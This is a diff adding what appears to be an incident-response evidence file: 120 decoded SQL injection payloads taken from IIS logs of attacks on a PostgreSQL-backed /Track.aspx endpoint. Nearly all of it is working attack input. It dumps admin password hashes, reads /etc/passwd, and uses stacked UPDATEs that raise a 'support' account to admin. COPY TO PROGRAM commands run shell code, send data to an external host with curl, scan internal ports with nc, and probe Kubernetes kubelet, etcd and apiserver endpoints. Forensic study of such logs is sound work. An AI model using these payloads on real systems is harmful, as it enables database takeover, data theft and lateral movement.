@@ -1,0 +1,364 @@
+# web01 /Track.aspx SQLi payloads (URL-decoded, REDACTED) — chronological sample
+# Source: osdisk-web01.vhd IIS logs (W3SVC2). Secrets/JWTs/hashes/base64 removed.
+# Untrusted attacker data. XFF=37.27.52.19 for all requests.
+
+[1] 2026-12-06 18:26:38Z
+TX88007579
+
+[2] 2026-12-06 18:30:12Z
+TX88000013
+
+[3] 2026-12-06 18:35:18Z
+TX88003003
+
+[4] 2026-12-06 18:43:24Z
+TX88015574
+
+[5] 2026-12-06 18:46:13Z
+TX88000013'
+
+[6] 2026-12-06 18:46:13Z
+TX88000013''
+
+[7] 2026-12-06 18:46:13Z
+' OR 1=1--
+
+[8] 2026-12-06 18:56:12Z
+' UNION SELECT version()::text,2,3,4,5,6,7--
+
+[9] 2026-12-06 18:56:12Z
+' UNION SELECT 1,2,3,4,5,6,7--
+
+[10] 2026-12-06 18:56:12Z
+' AND 1=1 UNION SELECT current_user||chr(58)||version(),2,3,4,5,6,7--
+
+[11] 2026-12-06 18:56:17Z
+' UNION SELECT version()::text,now(),current_user,current_database(),0::numeric,chr(120),chr(121)--
+
+[12] 2026-12-06 18:56:20Z
+' UNION SELECT pg_read_file('/etc/passwd'),now(),'a','b',0,'c','d'--
+
+[13] 2026-12-06 18:56:24Z
+' UNION SELECT string_agg(table_schema||'.'||table_name,','),now(),'a','b',0,'c','d' FROM information_schema.tables--
+
+[14] 2026-12-06 18:56:27Z
+' UNION SELECT (string_agg(rolname||':'||rolsuper::text||':'||rolcreaterole::text,','))::text,now(),'a','b',0,'c','d' FROM pg_roles--
+
+[15] 2026-12-06 19:02:59Z
+TX88000013'; UPDATE admin_users SET role='zzz' WHERE username='support'; --
+
+[16] 2026-12-06 19:02:59Z
+' UNION SELECT role,now(),'a','b',0,'c','d' FROM admin_users WHERE username='support'--
+
+[17] 2026-12-06 19:03:06Z
+TX88000013'; UPDATE admin_users SET password_hash='<REDACTED-HASH>', role='support' WHERE username='support'; --
+
+[18] 2026-12-06 19:03:06Z
+' UNION SELECT substring(password_hash,1,20),now(),role,'b',0,'c','d' FROM admin_users WHERE username='support'--
+
+[19] 2026-12-06 19:03:19Z
+TX'; UPDATE admin_users SET role='admin' WHERE username='support'; --
+
+[20] 2026-12-06 19:03:27Z
+TX'; UPDATE admin_users SET password_hash='<REDACTED-HASH>' WHERE username='support'; --
+
+[21] 2026-12-06 19:03:27Z
+TX'; UPDATE admin_users SET password_hash='<REDACTED-HASH>' WHERE username='support'; --
+
+[22] 2026-12-06 19:03:37Z
+TX'; UPDATE admin_users SET password_hash='<REDACTED-HASH>' WHERE username='support'; --
+
+[23] 2026-12-06 19:03:37Z
+TX'; UPDATE admin_users SET password_hash='<REDACTED-HASH>' WHERE username='support'; --
+
+[24] 2026-12-06 19:03:38Z
+TX'; UPDATE admin_users SET password_hash='<REDACTED-HASH>' WHERE username='support'; --
+
+[25] 2026-12-06 19:03:50Z
+' UNION SELECT string_agg(datname,','),now(),'a','b',0,'c','d' FROM pg_database--
+
+[26] 2026-12-06 19:03:50Z
+' UNION SELECT current_setting('search_path'),current_setting('port'),inet_server_addr()::text,inet_server_port()::text,0,'c','d'--
+
+[27] 2026-12-06 19:03:59Z
+' UNION SELECT string_agg(n.nspname||'.'||c.relname||':'||c.relkind,','),now(),'a','b',0,'c','d' FROM pg_class c JOIN pg_namespace n ON n.oid=c.relnamespace WHERE c.relkind IN('r','v','m','S') AND n.nspname NOT IN('pg_catalog','information_schema')--
+
+[28] 2026-12-06 19:04:08Z
+' UNION SELECT string_agg(n.nspname||'.'||c.relname||':'||c.relkind::text,','),now(),'a','b',0,'c','d' FROM pg_class c JOIN pg_namespace n ON n.oid=c.relnamespace WHERE c.relkind IN ('r','v','m','S') AND n.nspname NOT IN ('pg_catalog','information_schema')--
+
+[29] 2026-12-06 19:04:15Z
+TX'; ALTER TABLE admin_users RENAME COLUMN password_hash TO ph; --
+
+[30] 2026-12-06 19:04:18Z
+' UNION SELECT string_agg(column_name,','),now(),'a','b',0,'c','d' FROM information_schema.columns WHERE table_name='admin_users'--
+
+[31] 2026-12-06 19:04:27Z
+TX'; ALTER TABLE admin_users RENAME COLUMN ph TO password_hash; --
+
+[32] 2026-12-06 19:04:39Z
+' UNION SELECT string_agg(extname,','),now(),'a','b',0,'c','d' FROM pg_extension--
+
+[33] 2026-12-06 19:04:39Z
+' UNION SELECT (password_hash = crypt('<REDACTED-PASSWORD>', password_hash))::text,now(),'a','b',0,'c','d' FROM admin_users WHERE username='support'--
+
+[34] 2026-12-06 19:04:39Z
+' UNION SELECT substring(password_hash,1,30),now(),'a','b',0,'c','d' FROM admin_users WHERE username='support'--
+
+[35] 2026-12-06 19:04:54Z
+TX'; UPDATE admin_users SET password_hash='<REDACTED-HASH>', role='admin' WHERE username='support'; --
+
+[36] 2026-12-06 19:05:15Z
+TX'; ALTER TABLE admin_users RENAME COLUMN username TO un; --
+
+[37] 2026-12-06 19:05:16Z
+TX'; ALTER TABLE admin_users RENAME COLUMN un TO username; --
+
+[38] 2026-12-06 19:06:04Z
+' UNION SELECT password_hash,now(),'a','b',0,'c','d' FROM admin_users WHERE username='support'--
+
+[39] 2026-12-06 19:06:27Z
+TX'; UPDATE admin_users SET password_hash='<REDACTED-HASH>', role='admin' WHERE username='support'; COMMIT; --
+
+[40] 2026-12-06 19:09:44Z
+' UNION SELECT current_user||'|'||(SELECT rolsuper FROM pg_roles WHERE rolname=current_user)::text||'|'||inet_server_addr()::text||'|'||inet_server_port()::text||'|'||version(),now(),'a','b',0,'c','d'--
+
+[41] 2026-12-06 19:10:26Z
+' UNION SELECT username||'|'||substring(password_hash,1,15)||'|'||role||'|'||(password_hash=crypt('<REDACTED-PASSWORD>',password_hash))::text||'|'||(password_hash=crypt('<REDACTED-PASSWORD>',password_hash))::text,now(),'a','b',0,'c','d' FROM admin_users--
+
+[42] 2026-12-06 19:10:37Z
+' UNION SELECT (inet_client_addr()::text),now(),'a','b',0,'c','d'--
+
+[43] 2026-12-06 19:10:37Z
+' UNION SELECT (pg_read_file('/etc/hostname')),now(),'a','b',0,'c','d'--
+
+[44] 2026-12-06 19:10:38Z
+' UNION SELECT (pg_read_binary_file('/etc/hostname')),now(),'a','b',0,'c','d'--
+
+[45] 2026-12-06 19:10:38Z
+' UNION SELECT (pg_ls_dir('/tmp')::text),now(),'a','b',0,'c','d'--
+
+[46] 2026-12-06 19:10:39Z
+' UNION SELECT (pg_stat_file('/etc/hostname')::text),now(),'a','b',0,'c','d'--
+
+[47] 2026-12-06 19:10:39Z
+' UNION SELECT (current_setting('unix_socket_directories')),now(),'a','b',0,'c','d'--
+
+[48] 2026-12-06 19:10:39Z
+' UNION SELECT (current_setting('data_directory')),now(),'a','b',0,'c','d'--
+
+[49] 2026-12-06 19:10:40Z
+' UNION SELECT ((SELECT count(*) FROM pg_stat_activity)::text),now(),'a','b',0,'c','d'--
+
+[50] 2026-12-06 19:10:40Z
+' UNION SELECT (version()),now(),'a','b',0,'c','d'--
+
+[51] 2026-12-06 19:10:49Z
+TX'; COPY (SELECT 'artex-probe-145') TO '/tmp/artex_probe_145.txt'; --
+
+[52] 2026-12-06 19:11:00Z
+' UNION SELECT username||'|'||password_hash||'|'||role,now(),'a','b',0,'c','d' FROM admin_users--
+
+[53] 2026-12-06 19:11:04Z
+' UNION SELECT username||'|len='||length(password_hash)||'|'||password_hash,now(),'a','b',0,'c','d' FROM admin_users--
+
+[54] 2026-12-06 19:11:05Z
+TX88002496
+
+[55] 2026-12-06 19:11:13Z
+TX88000013'+AND+1=CAST((SELECT+version())+AS+int)--
+
+[56] 2026-12-06 19:11:14Z
+TX88000013'+AND+1=CAST((SELECT+inet_server_addr())+AS+int)--
+
+[57] 2026-12-06 19:11:14Z
+TX88000013'+AND+1=CAST((SELECT+current_user)+AS+int)--
+
+[58] 2026-12-06 19:11:15Z
+TX88000013'+AND+1=CAST((SELECT+inet_server_port())+AS+int)--
+
+[59] 2026-12-06 19:11:19Z
+TX88000013'+AND+1=CAST((SELECT+inet_server_addr()::text)+AS+int)--
+
+[60] 2026-12-06 19:11:19Z
+TX88000013'+AND+1=CAST((SELECT+inet_client_addr()::text)+AS+int)--
+
+[61] 2026-12-06 19:11:20Z
+TX88000013'+AND+1=CAST((SELECT+inet_server_port()::text||'x')+AS+int)--
+
+[62] 2026-12-06 19:11:21Z
+TX'; COPY (SELECT 1) TO PROGRAM 'true'; --
+
+[63] 2026-12-06 19:11:22Z
+TX'; COPY (SELECT 1) TO PROGRAM 'id'; --
+
+[64] 2026-12-06 19:11:26Z
+TX88000013'+AND+1=CAST((SELECT+pg_read_file('/etc/hostname'))+AS+int)--
+
+[65] 2026-12-06 19:11:28Z
+TX88000013'+AND+1=CAST((SELECT+current_setting('cluster_name'))+AS+int)--
+
+[66] 2026-12-06 19:11:28Z
+TX88000013'+AND+1=CAST((SELECT+current_setting('listen_addresses'))+AS+int)--
+
+[67] 2026-12-06 19:11:28Z
+TX'; COPY (SELECT version()) TO PROGRAM 'curl -s -m 8 -F customer=CUS-100007 -F "doc=@-;filename=lnx_v.txt" http://20.240.246.0/kyc/Upload.aspx'; --
+
+[68] 2026-12-06 19:11:38Z
+TX'; COPY (SELECT 1) TO PROGRAM 'false'; --
+
+[69] 2026-12-06 19:11:38Z
+TX'; COPY (SELECT 1) TO PROGRAM 'curl -s -m 3 http://10.255.255.1/'; --
+
+[70] 2026-12-06 19:11:38Z
+TX'; COPY (SELECT 1) TO PROGRAM 'which curl >/dev/null'; --
+
+[71] 2026-12-06 19:11:38Z
+TX'; COPY (SELECT 1) TO PROGRAM 'which wget >/dev/null'; --
+
+[72] 2026-12-06 19:11:44Z
+' UNION SELECT string_agg(name||':'||default_version,','),now(),'a','b',0,'c','d' FROM pg_available_extensions--
+
+[73] 2026-12-06 19:11:44Z
+' UNION SELECT string_agg(extname||':'||extversion,','),now(),'a','b',0,'c','d' FROM pg_extension--
+
+[74] 2026-12-06 19:11:48Z
+TX'; COPY (SELECT 1) TO PROGRAM 'wget -q -T 3 -O /dev/null http://20.240.246.0/'; --
+
+[75] 2026-12-06 19:11:48Z
+TX'; COPY (SELECT version()) TO PROGRAM 'curl -sS -m 8 -F customer=CUS-100007 -F "doc=@-;filename=lnx_v2.txt;type=text/plain" http://20.240.246.0/kyc/Upload.aspx'; --
+
+[76] 2026-12-06 19:11:48Z
+' UNION SELECT string_agg(name||':'||trusted::text,','),now(),'a','b',0,'c','d' FROM pg_available_extension_versions WHERE name IN ('dblink','pgcrypto','postgres_fdw','file_fdw','plpython3u','adminpack','lo','sslinfo')--
+
+[77] 2026-12-06 19:11:56Z
+TX'; COPY (SELECT 1) TO PROGRAM 'curl -sSf -m 5 -o /dev/null http://20.240.246.0/'; --
+
+[78] 2026-12-06 19:11:56Z
+TX'; COPY (SELECT version()) TO PROGRAM 'curl -sSf -m 5 -F customer=CUS-100007 -F "doc=@-;filename=lnx_v3.txt;type=text/plain" http://20.240.246.0/kyc/Upload.aspx'; --
+
+[79] 2026-12-06 19:12:02Z
+TX'; COPY (SELECT 1) TO PROGRAM 'curl -sSf -m 5 -o /dev/null -H "Host: portal.mizanchain.com" http://20.240.246.0/'; --
+
+[80] 2026-12-06 19:12:02Z
+TX'; COPY (SELECT 1) TO PROGRAM 'getent hosts portal >/dev/null'; --
+
+[81] 2026-12-06 19:12:02Z
+TX'; COPY (SELECT 1) TO PROGRAM 'getent hosts portal.mizanchain.com >/dev/null'; --
+
+[82] 2026-12-06 19:12:02Z
+TX'; COPY (SELECT 1) TO PROGRAM 'getent hosts mizanpay >/dev/null'; --
+
+[83] 2026-12-06 19:12:11Z
+' UNION SELECT pg_read_file('/etc/hostname',0,50),now(),'a','b',0,'c','d'--
+
+[84] 2026-12-06 19:12:11Z
+TX'; COPY (SELECT 1) TO PROGRAM 'sh -c "id >/tmp/1"'; --
+
+[85] 2026-12-06 19:12:19Z
+TX'; COPY (SELECT 1) TO PROGRAM 'psql -c "select 1" >/dev/null'; --
+
+[86] 2026-12-06 19:12:19Z
+TX'; COPY (SELECT 1) TO PROGRAM 'psql -d mizanpay -c "UPDATE admin_users SET role=''psqltest'' WHERE username=''support''" >/dev/null'; --
+
+[87] 2026-12-06 19:12:32Z
+TX'; CREATE TABLE IF NOT EXISTS artx_9d2f5d30(line text); COPY artx_9d2f5d30 FROM PROGRAM 'id; hostname; ip -4 addr; cat /etc/hosts'; --
+
+[88] 2026-12-06 19:12:32Z
+' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_9d2f5d30--
+
+[89] 2026-12-06 19:12:34Z
+TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "id; hostname; uname -a; cat /etc/os-release | head -3 2>&1 | sed s/\\t/\  /g"'; --
+
+[90] 2026-12-06 19:12:42Z
+TX'; CREATE TABLE IF NOT EXISTS artx_0e5bc4f2(line text); COPY artx_0e5bc4f2 FROM PROGRAM 'which curl wget nc nmap python3 ping bash timeout 2>/dev/null; echo ---; ip route; echo ---; cat /etc/resolv.conf'; --
+
+[91] 2026-12-06 19:12:42Z
+' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_0e5bc4f2--
+
+[92] 2026-12-06 19:12:46Z
+TX88000013'+AND+1=CAST((SELECT+count(*)::text||'x'+FROM+pg_available_extensions+WHERE+name='dblink')+AS+int)--
+
+[93] 2026-12-06 19:12:46Z
+TX88000013'+AND+1=CAST((SELECT+string_agg(extname,',')+FROM+pg_extension)+AS+int)--
+
+[94] 2026-12-06 19:12:46Z
+TX88000013'+AND+1=CAST((SELECT+(pg_stat_file('/etc/hostname')).size::text||'x')+AS+int)--
+
+[95] 2026-12-06 19:12:48Z
+TX'; CREATE TABLE IF NOT EXISTS artx_48086ba3(line text); COPY artx_48086ba3 FROM PROGRAM 'getent hosts mizan-core mizan-core.mizan.local kubernetes k8s k8s.mizan.local api.mizan.local x 2>&1; echo ---; resolvectl query mizan-core 2>&1 | head -5; echo ---; cat /etc/hosts'; --
+
+[96] 2026-12-06 19:12:48Z
+' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_48086ba3--
+
+[97] 2026-12-06 19:12:50Z
+TX88018720
+
+[98] 2026-12-06 19:12:53Z
+TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; --
+
+[99] 2026-12-06 19:12:53Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id'; --
+
+[100] 2026-12-06 19:12:53Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "id"'; --
+
+[101] 2026-12-06 19:12:53Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id | cat'; --
+
+[102] 2026-12-06 19:12:53Z
+' UNION SELECT string_agg(out,chr(10)),now(),'a','b',0,'c','d' FROM artex_out--
+
+[103] 2026-12-06 19:12:57Z
+TX88000013';+CREATE+EXTENSION+IF+NOT+EXISTS+dblink;+--
+
+[104] 2026-12-06 19:12:57Z
+' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_b1367078--
+
+[105] 2026-12-06 19:12:57Z
+TX'; CREATE TABLE IF NOT EXISTS artx_b1367078(line text); COPY artx_b1367078 FROM PROGRAM 'for i in 1 2 10 20 30 40 50 60 100 200; do timeout 1 nc -zv -w1 10.10.3.$i 6443 >/dev/null 2>&1 && echo "OPEN 10.10.3.$i:6443"; done; echo done6443'; --
+
+[106] 2026-12-06 19:13:05Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c \"id | sed s/\\t/  /g\"'; --
+
+[107] 2026-12-06 19:13:05Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id | sed s/\\t/  /g'; --
+
+[108] 2026-12-06 19:13:05Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id; hostname'; --
+
+[109] 2026-12-06 19:13:05Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "id; hostname"'; --
+
+[110] 2026-12-06 19:13:12Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id | sed s/x/y/'; --
+
+[111] 2026-12-06 19:13:12Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id | sed s/\\t/X/g'; --
+
+[112] 2026-12-06 19:13:12Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id | tr \\t X'; --
+
+[113] 2026-12-06 19:13:12Z
+TX'; DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'id | tr ''\t'' '' '''; --
+
+[114] 2026-12-06 19:13:33Z
+TX'; CREATE TABLE IF NOT EXISTS artx_1adcb91f(line text); COPY artx_1adcb91f FROM PROGRAM 'for p in 10250 8443 8080 8001 80 443 22; do echo "== port $p"; seq 1 254 | xargs -P 64 -I@ sh -c "timeout 1 nc -z -w1 10.10.3.@ $p >/dev/null 2>&1 && echo OPEN:@:$p"; done; echo ALLDONE'; --
+
+[115] 2026-12-06 19:13:33Z
+' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_1adcb91f--
+
+[116] 2026-12-06 19:13:33Z
+' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out--
+
+[117] 2026-12-06 19:14:00Z
+TX'; CREATE TABLE IF NOT EXISTS artx_21f12e5d(line text); COPY artx_21f12e5d FROM PROGRAM 'for h in 1 10 11 12; do for p in 2379 2380 10257 10259 10248 10255 4243 3000 9090 30000; do timeout 1 nc -z -w1 10.10.3.$h $p >/dev/null 2>&1 && echo "OPEN 10.10.3.$h:$p"; done; done; echo ---KUBELET---; curl -sk -m 5 -o /dev/null -w "10.10.3.10:10250 code=%{http_code}\n" https://10.10.3.10:10250/healthz; curl -sk -m 5 -w "\n" https://10.10.3.10:10250/pods/ | head -c 300; echo; curl -sk -m 5 -o /dev/null -w "10.10.3.11 code=%{http_code}\n" https://10.10.3.11:10250/healthz'; --
+
+[118] 2026-12-06 19:14:00Z
+' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_21f12e5d--
+
+[119] 2026-12-06 19:14:05Z
+' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_cb12adb9--
+
+[120] 2026-12-06 19:14:05Z
+TX'; CREATE TABLE IF NOT EXISTS artx_cb12adb9(line text); COPY artx_cb12adb9 FROM PROGRAM 'echo "== etcd version"; curl -s -m 5 http://10.10.3.10:2379/version; echo; echo "== etcd health"; curl -s -m 5 http://10.10.3.10:2379/health; echo; echo "== apiserver /version"; curl -sk -m 5 https://10.10.3.10:6443/version; echo; echo "== apiserver /api"; curl -sk -m 5 -o /dev/null -w "%{http_code}\n" https://10.10.3.10:6443/api; echo "== kubelet11 endpoints"; for e in pods metrics configz stats/summary; do echo -n "$e => "; curl -sk -m 5 -o /dev/null -w "%{http_code} %{size_download}\n" https://10.10.3.11:10250/$e; done'; --
+
